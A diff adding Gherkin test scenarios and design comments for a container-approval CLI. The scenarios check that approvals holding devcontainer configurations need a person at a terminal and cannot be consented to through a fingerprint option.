+    And a seeded matching approval at generation "1"
+    When doctor inspects before and after the devcontainer change "rewrite the bytes of the checkout file the folder's link points to"
+    Then both inspections report matching approval and identical independently calculated fingerprints
+    And the active approval bytes and generation are unchanged
+  # Also superseded by the image-label change: the "hidden image label requests a user" rows of
+  # ID-APPROVAL-27, ID-APPROVAL-55, ID-RUN-09's preflight table and the ID-MANIFEST rows whose label
+  # holds a key other than name and customizations; the existing label scenarios keep an unreadable label refused, and ID-APPROVAL-94 covers what is accepted.
+  # The initializeCommand rows noted above swap to a build defect, not to a host-command one.
+  # What else the CLI derives from --workspace-folder, measured with 0.86.0 on a run that used the
+  # private directory: the name of the derived features image ("vsc-<base name of the folder>-<hash
+  # of its path>-features", so a run with a local feature leaves one more image tag in the engine
+  # than a run with the checkout as the folder; the layers are shared and the label cleanup does not
+  # remove tags, left for a later item), and the ${localWorkspaceFolder} variables above. The
+  # container's labels hold only the run's own label and devcontainer.metadata, the container name
+  # is the engine's, and the workspace mount and folder are the generated file's. So nothing the
+  # person approved depends on it: the approval still names the checkout (its checkout member, the
+  # fingerprint and the bind at /workspace), and the run directory appears in no approved value.
+
+  # A stable copy, after review (replaces "a copy in the run's private directory" above). A copy
+  # made in each run's own directory would make the CLI derive a new features image name per run
+  # (vsc-<folder base name>-<hash of the folder path>-features) and leave a tag in the engine every
+  # time. So the copy lives at <control state>/features/<sha-256 of the approved settings, 64 hex
+  # digits>/, with the configuration at .devcontainer/devcontainer.json and each approved local
+  # feature folder at its relative place below .devcontainer. The name is the approval's, so the
+  # CLI's image name is the same for every run of one approval and the image is reused. Each run
+  # checks the copy before using it: every feature folder in it must have the approved digest and
+  # the configuration the approved bytes. A copy that is absent or fails is rebuilt from the checkout
+  # into a temporary folder, checked against the approved digests, and renamed into place; a folder
+  # that does not match is approval "changed" as above. A run that finds a good copy does not read
+  # the checkout's feature folders at all. The control state is outside the checkout and is not
+  # mounted, so the workload cannot reach the copy. The copy is kept after the run; removing it is a
+  # later item.
+
+  # The person, 2026-12-09: an approval that holds a devcontainer configuration is approved by the
+  # person at a terminal, as one with a network allowlist or credentials is. The configuration can
+  # hold initializeCommand, privileged, capAdd or host mounts, so no --fingerprint option consents
+  # to it, whatever its value; the refusal precedes the format and mismatch checks. A caller with no
+  # terminal gets the needs-approval exit from run, and the person approves at a terminal.
+  @slice-111 @ID-APPROVAL-104 @local-engine-fixture
+  Scenario Outline: The optional exact fingerprint refuses an approval that holds a devcontainer configuration without a terminal
+    Given an approval checkout and isolated host state
+    And approval state is "<state>"
+    When approve runs without a terminal with the independently calculated exact fingerprint and "<mode>"
+    Then it reports approval problem "approve.terminal-required" with exit 1
+    And its guidance names "itos container approve" and "terminal"
+    And it never prompts or records approval
+    And the approval checkout and host state are unchanged
+    And no engine mutation or image acquisition was attempted
+
+    Examples:
+      | state    | mode                       |
+      | missing  | plain                      |
+      | missing  | --json                     |
+      | missing  | inherited ITOS_JSON=1      |
+      | missing  | ITOS_JSON=1 with --no-json |
+      | matching | --json                     |
+
+  @slice-111 @ID-APPROVAL-105 @local-engine-fixture
+  Scenario Outline: No fingerprint option can consent to an approval that holds a devcontainer configuration
+    Given an approval checkout and isolated host state
+    And the devcontainer CLI merges "privileged" as true
+    When approve runs without a terminal with fingerprint "<fingerprint>" as JSON
+    Then it reports approval problem "approve.terminal-required" with exit 1
+    And its guidance names "itos container approve" and "terminal"
+    And no approval record or frozen input is produced
+    And the approval checkout and host state are unchanged
+
+    Examples:
+      | fingerprint                                |
+      | a SHA-256 fingerprint for another checkout |
+      | uppercase hexadecimal                      |
+      | a bare hexadecimal digest without sha256:  |
+      | an empty flag value                        |
+      | a short digest                             |
